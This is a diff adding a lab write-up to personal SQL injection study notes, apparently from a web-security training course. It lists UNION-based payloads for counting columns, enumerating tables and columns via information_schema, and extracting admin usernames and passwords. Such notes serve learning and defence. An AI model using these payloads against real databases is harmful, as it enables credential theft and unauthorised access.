@@ -42,3 +42,29 @@ SQL Injection is a vulnerability where an attacker can interfere with the querie
     *   MySQL: `-- ` (with a space) or `#` (URL encoded as `%23`)
 *   **URL Encoding:** Spaces can be encoded as `+` or `%20`. Single quotes `'` are encoded as `%27`.
 *   **Database differences:** Always identify the database type first (e.g., Oracle vs MySQL) because payload syntax differs significantly (e.g., dummy tables, version functions).
+
+---
+
+## 🧪 Lab 5: Listing Database Contents on Non-Oracle Databases (Practitioner Level)
+**Concept:** Using `information_schema` to enumerate tables, columns, and extract user credentials from MySQL/MSSQL databases.
+
+**1. Determine Columns:**
+*   Used `ORDER BY 1--+` and `ORDER BY 2--+`. 
+*   *Note:* Error occurred at `3`, meaning there are **2 columns**.
+*   *Syntax Note:* Since this is likely MSSQL or MySQL, the comment `#` failed, so we used `--+` (dash, dash, space) to comment out the rest of the query.
+
+**2. Find Text Column:**
+*   Payload: `' UNION SELECT 'abc', NULL--+` (or `NULL, 'abc'`)
+*   Result: Confirmed which column allows string data. *(Update this line after you test it)*
+
+**3. Enumerate Table Names:**
+*   Payload: `' UNION SELECT table_name, NULL FROM information_schema.tables--+`
+*   Result: Found a table named `users_xxxxxx` (e.g., `users_vqgqzu`).
+
+**4. Enumerate Column Names:**
+*   Payload: `' UNION SELECT column_name, NULL FROM information_schema.columns WHERE table_name = 'users_xxxxxx'--+`
+*   Result: Found columns like `username_yyyy` and `password_zzzz`.
+
+**5. Extract Data & Login:**
+*   Payload: `' UNION SELECT username_yyyy, password_zzzz FROM users_xxxxxx--+`
+*   Result: Extracted admin credentials and logged in to solve the lab.
